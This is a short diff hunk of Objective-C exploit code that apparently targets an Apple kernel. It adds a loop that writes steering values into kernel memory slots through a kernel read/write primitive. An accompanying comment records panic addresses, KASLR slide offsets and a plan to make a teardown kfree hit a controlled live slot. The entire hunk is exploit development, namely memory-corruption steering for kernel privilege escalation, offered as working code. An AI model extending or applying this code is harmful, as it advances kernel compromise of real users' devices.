@@ -1248,6 +1248,34 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     [self emit:[NSString stringWithFormat:@"KRW SMEAR %@ start base=%@ "
                       @"probes=%lu", tag, KRWHex64(base),
                (unsigned long)probeCount]];
+    // beta59: PRE-steer the slot qwords BEFORE the probe loop. Beta57/58
+    // both died at the window-0x1e0 load itself -- bomb at freeze+~49-50
+    // in both runs (beta57: kfree victim slide+0xb887558, panic 180724;
+    // beta58: aperture, x8=slide+0xb887558, lr-link 0x8d13848 -- 44 B
+    // from #16/#17's 0x8d1381c, same teardown fn, task aned, panic
+    // 181403) -- BEFORE the in-loop steer write of 0x1e0 could land, so
+    // the bomb kfree'd the untouched slot target. Pre-writing the steer
+    // first means the slot holds base+0x1000 at bomb time no matter which
+    // window-5 load anchors the +30 s fuse. Verdict: panic victim
+    // slide+0xb888300 = teardown kfree's the LIVE slot (steerable);
+    // slide+0xb887558 = a load-time copy in the program resource (kext
+    // walk); no panic = disarmed.
+    for (size_t steer = 0;
+         steer < sizeof(kSmearSlotSteerQwords) /
+                 sizeof(kSmearSlotSteerQwords[0]);
+         ++steer) {
+        uint64_t steerValue = base + (uint64_t)kSmearSlotSteerOffset;
+        NSError *steerError = nil;
+        BOOL steerOK = [self write64ExactAtAddress:
+                base + kSmearSlotSteerQwords[steer]
+                         value:steerValue error:&steerError];
+        [self emit:[NSString stringWithFormat:@"KRW SMEAR SLOT-STEER "
+                          @"+0x%03zx %@ (val %@)",
+                   (size_t)kSmearSlotSteerQwords[steer],
+                   steerOK ? @"ok" : @"failed",
+                   KRWHex64(steerValue)]];
+        (void)steerError;
+    }
     sKRWSmearProgressTag = tag;
     NSUInteger nonzero = 0;
     NSUInteger logged = 0;
